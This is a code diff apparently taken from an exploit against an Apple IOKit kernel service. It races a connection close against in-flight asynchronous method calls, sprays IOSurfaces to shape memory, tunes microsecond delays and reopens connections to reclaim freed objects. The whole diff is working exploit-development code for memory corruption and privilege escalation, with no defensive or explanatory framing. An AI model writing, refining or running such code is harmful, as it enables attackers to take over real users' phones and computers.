@@ -461,21 +461,41 @@
                             for (int ri = 0; ri < 24; ri++) {
                                 kp_io_connect_t rConn = 0;
                                 if (io->serviceOpen(srSvc, mach_task_self(), 0, &rConn) != KERN_SUCCESS || !rConn) continue;
+                                NSMutableArray *padSurfs = [NSMutableArray array];
                                 if (luOut) {
                                     uint64_t rLuIn = (uint64_t)bSid;
                                     size_t rLuSz = 0xc68;
                                     io->callMethod(rConn, 4, &rLuIn, 1, NULL, 0, NULL, NULL, luOut, &rLuSz);
+                                    for (int pi = 0; pi < 16; pi++) {
+                                        IOSurfaceRef ps = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+                                        if (ps) {
+                                            uint64_t pLuIn = (uint64_t)IOSurfaceGetID(ps);
+                                            size_t pLuSz = 0xc68;
+                                            io->callMethod(rConn, 4, &pLuIn, 1, NULL, 0, NULL, NULL, luOut, &pLuSz);
+                                            uint64_t pRef[2] = { 0x4b50383000000000ULL + (uint64_t)pi, 0 };
+                                            uint64_t pIn[3] = { 0x11220000ULL + (uint64_t)pi, pLuIn, 0x1ULL };
+                                            if (io->callAsyncStructMethod) {
+                                                io->callAsyncStructMethod(rConn, 17, raceWake, pRef, 2, pIn, sizeof(pIn), NULL, NULL);
+                                            } else {
+                                                io->callAsyncMethod(rConn, 17, raceWake, pRef, 2, NULL, 0, pIn, sizeof(pIn), NULL, NULL, NULL, NULL);
+                                            }
+                                            [padSurfs addObject:(__bridge id)ps];
+                                            CFRelease(ps);
+                                        }
+                                    }
                                 }
                                 kern_return_t retainKr = mach_port_mod_refs(mach_task_self(), rConn, MACH_PORT_RIGHT_SEND, 1);
                                 __block kern_return_t thAddKr = KERN_FAILURE;
                                 __block atomic_int gate = 0;
+                                const int rDelays[6] = { 0, 2, 5, 10, 20, 40 };
+                                int selDelayUs = rDelays[ri % 6];
                                 dispatch_group_async(rGrp, rQ, ^{
                                     uint64_t rRef[2] = { 0x4b50373500000001ULL + (uint64_t)ri, 0 };
                                     uint64_t rIn[3] = { 0x3344556677889900ULL + (uint64_t)ri, (uint64_t)bSid, 0x99aabbccddeeff00ULL };
                                     atomic_fetch_add_explicit(&gate, 1, memory_order_release);
                                     while (atomic_load_explicit(&gate, memory_order_acquire) < 3) {
                                     }
-                                    if ((ri & 3) == 1) usleep(1);
+                                    if (selDelayUs > 0) usleep((useconds_t)selDelayUs);
                                     thAddKr = io->callAsyncStructMethod ?
                                         io->callAsyncStructMethod(rConn, 17, raceWake, rRef, 2, rIn, sizeof(rIn), NULL, NULL) :
                                         io->callAsyncMethod(rConn, 17, raceWake, rRef, 2, NULL, 0, rIn, sizeof(rIn), NULL, NULL, NULL, NULL);
@@ -500,12 +520,18 @@
                                 while (atomic_load_explicit(&gate, memory_order_acquire) < 2) {
                                 }
                                 atomic_store_explicit(&gate, 3, memory_order_release);
-                                if ((ri & 3) == 2) usleep(1);
-                                if ((ri & 3) == 3) usleep(3);
                                 io->serviceClose(rConn);
                                 dispatch_group_wait(rGrp, DISPATCH_TIME_FOREVER);
+                                [padSurfs removeAllObjects];
                                 if (retainKr == KERN_SUCCESS) {
                                     mach_port_deallocate(mach_task_self(), rConn);
+                                }
+                                kp_io_connect_t repConns[4] = {0};
+                                for (int rpi = 0; rpi < 4; rpi++) {
+                                    io->serviceOpen(srSvc, mach_task_self(), 0, &repConns[rpi]);
+                                }
+                                for (int rpi = 0; rpi < 4; rpi++) {
+                                    if (repConns[rpi]) io->serviceClose(repConns[rpi]);
                                 }
                                 raceLastAdd = thAddKr;
                                 if (thAddKr == KERN_SUCCESS) {
